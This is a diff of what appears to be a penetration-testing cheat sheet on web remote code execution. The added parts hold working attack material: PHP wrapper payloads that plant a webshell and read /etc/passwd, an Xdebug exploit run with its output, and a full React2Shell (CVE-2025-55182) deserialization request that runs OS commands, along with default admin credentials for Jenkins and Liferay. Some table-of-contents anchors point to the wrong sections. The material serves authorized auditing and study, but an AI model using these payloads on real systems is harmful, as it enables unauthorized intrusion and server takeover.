@@ -26,15 +26,17 @@
 - ...
 
 #### II. Classic Web RCE techniques
-- [Technique 1 - RCE using an IBM Domino Web administration console](#Technique-1-RCE-using-an-IBM-Domino-Web-administration-console)
-- [Technique 2 - RCE using a Jenkins web-based groovy script console](#Technique-2-RCE-using-a-Jenkins-web-based-groovy-script-console)
-- [Technique 3 - RCE using a Liferay CMS web-based groovy script console](#Technique-3-RCE-using-a-Liferay-CMS-web-based-groovy-script-console)
-- [Technique 4 - RCE using native functionalities in SAS software](#Technique-4-RCE-using-native-functionalities-in-SAS-software)
-- [Technique 5 - RCE through exploitation of ASP.NET ViewState deserialization in .NET Web applications](#Technique-5-RCE-through-exploitation-of-ASPNET-ViewState-deserialization-in-NET-Web-applications)
-- [Technique 6 - RCE through exploitation of PHP wrappers in PHP Web applications](#Technique-6-RCE-through-exploitation-of-PHP-wrappers-in-PHP-Web-applications)
-- [Technique 7 - RCE through exploitation of insecure Java Remote Method Invocation APIs (Java RMI)](#Technique-7-RCE-through-exploitation-of-insecure-Java-Remote-Method-Invocation-APIs-Java-RMI)
-- [Technique 8 - RCE through exploitation of an open Java Debug Wire Protocol (JDWP) interface](#Technique-8-RCE-through-exploitation-of-an-open-Java-Debug-Wire-Protocol-JDWP-interface)
-- [Technique 9 - RCE through exploitation of an insufficiently hardened Citrix Virtual Apps portal](#Technique-9-RCE-through-exploitation-of-an-insufficiently-hardened-Citrix-Virtual-Apps-portal)
+- [Technique 1 - RCE through IBM DOMINO’s Web administration console](#Technique-1-RCE-using-an-IBM-Domino-Web-administration-console)
+- [Technique 2 - RCE through the Web-based Groovy script console in JENKINS](#Technique-2-RCE-using-a-Jenkins-web-based-groovy-script-console)
+- [Technique 3 - RCE through the Web-based Groovy script console in LIFERAY CMS](#Technique-3-RCE-using-a-Liferay-CMS-web-based-groovy-script-console)
+- [Technique 4 - RCE through native functionality in SAS software](#Technique-4-RCE-using-native-functionalities-in-SAS-software)
+- [Technique 5 - RCE through insecurely configured ASP.NET ViewState](#Technique-5-RCE-through-exploitation-of-ASPNET-ViewState-deserialization-in-NET-Web-applications)
+- [Technique 6 - RCE through the exploitation of PHP Wrappers in PHP Web applications](#Technique-6-RCE-through-exploitation-of-PHP-wrappers-in-PHP-Web-applications)
+- [Technique 7 - RCE through misconfigured Xdebug in a PHP Web application](#Technique-6-RCE-through-exploitation-of-PHP-wrappers-in-PHP-Web-applications)
+- [Technique 8 - RCE through misconfigured JAVA Remote Method Invocation APIs (Java RMI)](#Technique-7-RCE-through-exploitation-of-insecure-Java-Remote-Method-Invocation-APIs-Java-RMI)
+- [Technique 9 - RCE through an exposed JAVA Debug Wire Protocol (JDWP) interface](#Technique-8-RCE-through-exploitation-of-an-open-Java-Debug-Wire-Protocol-JDWP-interface)
+- [Technique 10 - RCE through security weaknesses in a CITRIX virtual apps porta](#Technique-9-RCE-through-exploitation-of-an-insufficiently-hardened-Citrix-Virtual-Apps-portal)
+- [Technique 11 - RCE through the exploitation of unpatched vulnerabilities](#Technique-9-RCE-through-exploitation-of-an-insufficiently-hardened-Citrix-Virtual-Apps-portal)
 - ...
 
 #### III. List of common paths for the DocumentRoot directory (Web root directory) [LINK](#III-List-of-common-paths-for-the-DocumentRoot-directory-Web-root-directory)
@@ -639,7 +641,7 @@ Note: Several PHP functions can be used in a webshell to execute OS commands suc
 -----------------
 
 ### II. Classic Web RCE techniques
-#### Technique 1. RCE using an IBM Domino Web administration console
+#### Technique 1: Remote Code Execution Through IBM Domino’s Web Administration Console
 ```
 ➤ Step 1. Log into the IBM Domino Web Administrator console and browse the Web Administrator database named "webadmin.nsf"
 	   - https://target-IP-or-Url/webadmin.nsf
@@ -648,7 +650,7 @@ Note: Several PHP functions can be used in a webshell to execute OS commands suc
 ➤ Step 4. Enter the OS command with any arguments directly in the "Domino Command" box and then click "Send"
 ```
 
-#### Technique 2. RCE using a Jenkins web-based groovy script console
+#### Technique 2: Remote Code Execution Through the Web-Based Groovy Script Console in Jenkins
 ```
 ➤ Step 1. Log into a Jenkins Web console with admin privileges (e.g. admin access is uncredentialed or whith default admin credentials 'admin:password' have not been changed)
 
@@ -661,7 +663,7 @@ Note: Several PHP functions can be used in a webshell to execute OS commands suc
 	   - print "ls /".execute().text					//for a Linux server
 ```
 
-#### Technique 3. RCE using a Liferay CMS web-based groovy script console
+#### Technique 3: Remote Code Execution Through the Web-Based Groovy Script Console in Liferay CMS
 ```
 ➤ Step 1. Log into a Liferay CMS Web portal with admin privileges (e.g. default admin credentials 'test@liferay.com:test')
 
@@ -678,7 +680,7 @@ Note: Several PHP functions can be used in a webshell to execute OS commands suc
 		println "out> $sout err> $serr"
 ```
 
-#### Technique 4. RCE using native functionalities in SAS software
+#### Technique 4: Remote Code Execution Through Native Functionality in SAS Software
 <i/>SAS software provides several native language features that can execute operating-system commands from a SAS session, including notably the X statement, the %SYSEXEC macro statement and the CALL SYSTEM routine.
 Note that SAS server security policies must permit the relevant functionality. OS command execution can be disabled. </i>
 ```    
@@ -695,7 +697,8 @@ Note that SAS server security policies must permit the relevant functionality. O
 ```
 
 
-#### Technique 5. RCE through exploitation of ASP.NET ViewState deserialization in .NET Web applications
+#### Technique 5. Remote Code Execution Through Insecurely Configured ASP.NET ViewState
+> Exploiting Insecure ASP.NET ViewState Deserialization for Remote Code Execution
 <i/>Note: It is generally possible to run code on a web server where a valid ViewState can be forged. This can be done if the MAC validation feature has been disabled or by knowing the validation and/or decryption keys and its algorithm used by the .NET Framework.</i>
 <i/>Usefull links: https://notsosecure.com/exploiting-viewstate-deserialization-using-blacklist3r-and-ysoserial-net and https://soroush.me/blog/2019/04/exploiting-deserialisation-in-asp-net-via-viewstate/</i>
 ```
@@ -754,31 +757,124 @@ Example 3 - Context: .Net framework > 4,5 and EnableViewStateMac=true and ViewSt
 
 ➤ Step 5. Send an HTTP POST request with the generated "_ViewState=<signed-encrypted-payload-generated-with-yoserial>" to a Web page of the target Website to execute arbitrary OS command on the underlying Windows server
 ```
-#### Technique 6. RCE through exploitation of PHP wrappers in PHP Web applications
+#### Technique 6. Remote Code Execution Through the Exploitation of PHP Wrappers in PHP Web Applications
+<i/>PHP wrappers enable to achieve Remote Code Execution (RCE) through LFI vulnerabilities when include functions have execute privileges.</i>
 ```
 ➤ Example 1 - Wrapper 'data://'
   -----------------------------
-   + Requirement: The attribute allow_url_include must be set. This configuration can be checked in the php.ini file.
-   + Examples:
-           - curl --user-agent "AUDIT" "https://example.com/?parameter=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7Pz4=&cmd=whoami"
-           - curl --user-agent "AUDIT" "https://example.com/?page=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7Pz4=&cmd=dir"
-             NOTE: the payload is "<?php system($_GET['cmd']);?>"
+   + The PHP stream wrapper 'data://' lets PHP read data embedded directly in a string, rather than from a separate file. 
+     PHP documents it as supporting reading, while writing and appending are not supported. It can be used by functions such as file_get_contents(), fopen(), and include.
+     The security impact depends on which function uses the wrapper and whether the application lets an attacker control the input.
 
+   + Requirements: 
+	 - User input reaches include, include_once, require, or require_once.
+	 - The application does not restrict the allowed filename or wrapper.
+	 - 'allow_url_include' is enabled. This configuration can be checked in the php.ini file.
+	 - 'allow_url_fopen' is also enabled, because PHP’s documentation states that 'allow_url_include' requires it.
+   
+   + Examples of payloads
+     # Validate LFI vulnerability and check if 'allow_url_include' is enable
+	   $ curl --user-agent "AUDIT" http://target.com/index.php?language=../../../../etc/passwd
+	   $ curl --user-agent "AUDIT" http://target.com/index.php?language=data://text/plain,<?php phpinfo(); ?>
+   
+     # Base64 Encoded PHP / Web Shell - Note: the payload is "<?php system($_GET['cmd']);?>"
+	   $ curl --user-agent "AUDIT" "https://example.com/home.php?parameter=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7Pz4=&cmd=whoami"
+	   $ curl --user-agent "AUDIT" "https://example.com/index.php?page=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7Pz4=&cmd=dir"
+
+     # Direct PHP code execution
+	   $ wget -qO- "http://target.com/index.php?page=data://text/plain,<?php system('id'); ?>"
+
+     # URL encoded version
+	   $ wget -qO- "http://target.com/index.php?page=data://text/plain,%3C%3Fphp%20system%28%27id%27%29%3B%20%3F%3E"
+```
+```
 ➤ Example 2 - Wrapper php://input
   -------------------------------
-   + Requirement: The attribute allow_url_include must be set. This configuration can be checked in the php.ini file.
-   + Examples:
-           - curl -X POST --data "<?php echo shell_exec('whoami'); ?>" "https://example.com/index.php?page=php://input%00" -k -v
-           - curl -X POST --data "<?php echo shell_exec('whoami'); ?>" "https://example.com/index.php?parameter=php://input"
+   + The 'php://input' wrapper reads raw POST data, allowing PHP code execution through POST requests.
+     Using 'php://input' generally requires URL-style inclusion to be permitted, so you should verify the exact PHP version and configuration rather than assume it works with both settings disabled.
+	 
+   + Requirements:
+    - The attribute allow_url_include must be set. This configuration can be checked in the php.ini file.
+    - User-controlled input reaches include or require	
+    - The application accepts php://input as the selected stream	
+    - The HTTP request has a suitable raw body	
+    - PHP treats the included stream as PHP source	
+    - URL-style stream inclusion is allowed in that environment	
 
+   + Examples of payloads
+     # Validate LFI vulnerability and 'php://input' support
+       $ curl "http://target.com/index.php?language=../../../../etc/passwd"
+       $ curl "http://target.com/view.php?file=../../../../etc/passwd"
+       $ curl -X POST --data '<?php echo "PHP Input Works!"; ?>' "http://target.com/index.php?language=php://input"
+       $ curl -X POST --data '<?php echo "PHP Input Works!"; ?>' "curl "http://target.com/view.php?file=php://input"
+
+     # Then send PHP code and execute OS commands via POST data
+       $ curl -X POST --data '<?php echo "PHP Input Works!"; ?>' "http://target.com/index.php?language=php://input"
+       $ curl -X POST --data "<?php echo shell_exec('whoami'); ?>" "https://example.com/index.php?page=php://input%00" -k -v
+       $ curl -X POST --data "<?php echo shell_exec('whoami'); ?>" "https://example.com/index.php?parameter=php://input"
+       $ curl -X POST --data '<?php system("id"); ?>' "http://target.com/index.php?page=php://input"
+	   
+     # Web shell via POST
+       $ curl -X POST --data '<?php system($_GET["cmd"]); ?>' "http://target.com/index.php?page=php://input&cmd=whoami"
+       $ curl -X POST --data '<?php system($_GET["cmd"]); ?>' "http://target.com/index.php?language=php://input&cmd=uname -a"
+```
+```
 ➤ Example 3 - Wrapper expect://
   --------------------------------
-   + Requirement: The expect wrapper doesn't required the allow_url_include configuration, the expect extension is required instead.
+   + Requirement: The 'expect' extension is required (note: it is usually disabled by default). The expect wrapper doesn't required the allow_url_include configuration.
    + Examples:
-           - curl --user-agent "AUDIT" "https://example.com/index.php?page=expect://whoami"
-           - curl --user-agent "AUDIT" "https://example.com/?parameter=expect://whoami"
+       $ curl --user-agent "AUDIT" "https://example.com/index.php?page=expect://whoami"
+       $ curl --user-agent "AUDIT" "https://example.com/?parameter=expect://whoami"
+       $ curl --user-agent "AUDIT" "http://target.com/index.php?page=expect://ls -la /"
+       $ curl --user-agent "AUDIT" "http://target.com/index.php?page=expect://cat /etc/passwd"
 ```
-#### Technique 7. RCE through exploitation of insecure Java Remote Method Invocation APIs (Java RMI)
+
+#### Technique 7: Remote Code Execution through misconfigured Xdebug in a PHP Web Application
+<i/>XDebug is a PHP extension used for debugging PHP code. When remote debugging mode is enabled with appropriate settings, an attacker can execute arbitrary PHP code on the target server by exploiting the debug protocol (DBGp).</i>
+```
++ Requirements:
+  - For XDebug version 2.x
+    + xdebug.remote_connect_back = 1
+    + xdebug.remote_enable = 1
+  - For XDebug version 3.x
+    + xdebug.mode = debug
+    + xdebug.discover_client_host = 1
+    + xdebug.client_host = 1
+
+➤ Example 1 - Attack from a Kali Linux VM
+
+	┌──(kali㉿kali)-[~/Documents/Tools/PHP-Xdebug]
+	└─$ python3 exploit-xdebug.py -t http://192.168.1.61/phpinfo.php -c 'shell_exec("whoami");' --dbgp-ip 192.168.1.147            
+	INFO - [+] Server ('0.0.0.0', 9000) started
+	INFO - [+] Server ('0.0.0.0', 9003) started
+	INFO - [+] Trigger debug session
+	INFO - [+] Recieve data from ('192.168.1.61', 50035)
+	INFO - [+] Recieve data: <?xml version="1.0" encoding="iso-8859-1"?>
+	<response xmlns="urn:debugger_protocol_v1" xmlns:xdebug="https://xdebug.org/dbgp/xdebug" command="eval" transaction_id="1"><property type="string" size="30" encoding="base64"><![CDATA[d2luLW41NzBqMjNnbjVmXGFkbWluaXN0cmF0b3IK]]></property></response>
+	
+	INFO - [+] Result: WindowsServer2022\administrator
+
+➤ Example 2 - Attack from a Windows VM
+
+	C:\Python314> python.exe .\PHP-Xdebug-RCE.txt -t http://target.com/home.php -c "shell_exec('whoami /all');" --dbgp-ip 192.168.1.144
+	INFO - [+] Server ('0.0.0.0', 9000) started
+	INFO - [+] Server ('0.0.0.0', 9003) started
+	INFO - [+] Trigger debug session
+	INFO - [+] Recieve data from ('192.168.1.61', 51609)
+	INFO - [+] Recieve data: <?xml version="1.0" encoding="iso-8859-1"?>
+	<response xmlns="urn:debugger_protocol_v1" xmlns:xdebug="https://xdebug.org/dbgp/xdebug" command="eval" transaction_id="1"><property type="string" size="2067" encoding="base64"><![CDATA[ClVTRVIgS<SNIP>sbC1rbm93biBncm91cCBTLTEtMi0xICAgICAgTWFuZGF0b3J5IGdyb3VwLCBFbmFibGVkIGJ5IGRlZmF1bHQsIEVuYWJsZWQgZ3JvdXAKTlQgQVVUSA==]]></property></response>
+	
+	INFO - [+] Result:
+	USER INFORMATION
+	----------------
+	
+	User Name                    SID
+	============================ ============================================
+	WindowsServer2022\svc_php S-1-5-21-3477406943-105822864-476898345-1004
+	<SNIP>
+```
+
+#### Technique 8. Remote Code Execution Through Misconfigured Java RMI
 <i/>Note: Insecure configuration of the Java RMI APIs used by multiple Java products could lead to unauthenticated remote code execution (RCE). Usefull links: https://book.hacktricks.xyz/network-services-pentesting/1099-pentesting-java-rmi and https://swisskyrepo.github.io/PayloadsAllTheThings/Java%20RMI/</i>
 ```
 ➤ Step 1. Identify JAVA RMI APIs that are exposed on the Internet or on the internal network of the company that you are auditing.
@@ -953,7 +1049,7 @@ Example 3 - Context: .Net framework > 4,5 and EnableViewStateMac=true and ViewSt
 	     # configure also the payload if needed
 	     run
 ```
-#### Technique 8. RCE through exploitation of an open Java Debug Wire Protocol (JDWP) interface
+#### Technique 9. Remote Code Execution Through an Exposed Java Debug Wire Protocol (JDWP) Interface
 <i/>Note: The Java Debug Wire Protocol lacks of authentication and encryption mechanisms.</i>
 ```
 ➤ Step 1. Use the NMAP port scanner to discover a Java Debug Wire Protocol (JDWP) interface exposed on your target network.
@@ -992,8 +1088,7 @@ Example 3 - Context: .Net framework > 4,5 and EnableViewStateMac=true and ViewSt
 	     |_
 
 ```
-#### Technique 9. RCE through exploitation of an insufficiently hardened Citrix Virtual Apps portal
-
+#### Technique 10. Remote Code Execution Through Security Weaknesses in a Citrix Virtual Apps Portal
 <i/>There are multiple ways to bypass Citrix restrictions and execute OS commands if a Citrix Virtual Apps portal is not properly hardened.
 Very often Citrix portals publish at least Web browser(s) software and MS Office software.</i>
 
@@ -1106,6 +1201,65 @@ Example 6 - Use keyboard shortcuts and hotkeys to break-out from a Citrix restri
 > ALT + F2				Cycle through programs 
 > ALT+PLUS				Alt+TAB
 > ALT+MINUS				ALT+SHIFT+TAB
+```
+#### Technique 11: Remote Code Execution Through the Exploitation of Unpatched Vulnerabilities
+```
+Example 1 - React2Shell (CVE-2025-55182 - Unauthenticated React Server Components Flight Protocol Deserialization RCE) 
+
++ Notes:
+  - React2Shell affects vulnerable React Server Components releases including 19.0.0, 19.1.0, 19.1.1, and 19.2.0; the corresponding fixed React releases include 19.0.1, 19.1.2, and 19.2.1. 
+  - For Next.js, compare the deployed version against the vendor’s affected-version guidance rather than inferring it from the browser bundle. Vercel’s bulletin identifies Next.js 15.0.0 through 16.0.6 as affected and recommends upgrading affected deployments
+
+➤ Step 1: Determine whether the deployed React or React Server Components version is affected by React2Shell (CVE-2025-55182).
+        > Use a React2Shell scanner (python script) from a reputable GitHub page
+		> Use Nmap’s react2shell.nse. 
+		  $ nmap -sV --script ./nse/detect_react2shell.nse -p 3000,443 --script-args detect_react2shell.verbose=true target.example.com
+
+➤ Step 2: Send a malicious HTTP POST request with the OS command to execute in the parameter "_response" (e.g., process.mainModule.require('child_process').execSync('WHOAMI').toString().trim();).
+
+		POST / HTTP/1.1
+		Host: 192.168.XX.XX:3000
+		Next-Action: x
+		Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryx8jO2oVc6SWP3Sad
+		Content-Length: 762
+		
+		------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+		Content-Disposition: form-data; name="0"
+		{
+		  "then": "$1:__proto__:then",
+		  "status": "resolved_model",
+		  "reason": -1,
+		  "value": "{\"then\":\"$B1337\"}",
+		  "_response": {
+		    "_prefix": "var res=process.mainModule.require('child_process').execSync('whoami').toString().trim();;throw Object.assign(new Error('NEXT_REDIRECT'),{digest: `NEXT_REDIRECT;push;/login?a=${res};307;`});",
+		    "_chunks": "$Q2",
+		    "_formData": {
+		      "get": "$1:constructor:constructor"
+		    }
+		  }
+		}
+		------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+		Content-Disposition: form-data; name="1"
+		"$@0"
+		------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+		Content-Disposition: form-data; name="2"
+		[]
+		------WebKitFormBoundaryx8jO2oVc6SWP3Sad--
+
+➤ Step 3: Receive the result of your OS command in the header 'x-action-redirect:' of the HTTP response
+
+		HTTP/1.1 303 See Other
+		Vary: rsc, next-router-state-tree, next-router-prefetch, next-router-segment-prefetch, Accept-Encoding
+		Cache-Control: no-store, must-revalidate
+		x-action-redirect: /login?a=Windowserver2022\administrator;push
+		content-type: text/x-component
+		date: Sat, 21 Nov 2026 07:18:06 GMT
+		Connection: keep-alive
+		Keep-Alive: timeout=5
+		Content-Length: 8147
+		
+		2:I["(app-pages-browser)/./node_modules/next/dist/next-devtools/userspace/app/segment-explorer-node.js",["app-pages-internals","static/chunks/app-pages-internals.js"],"SegmentViewNode"]
+
 ```
 -----------------
 
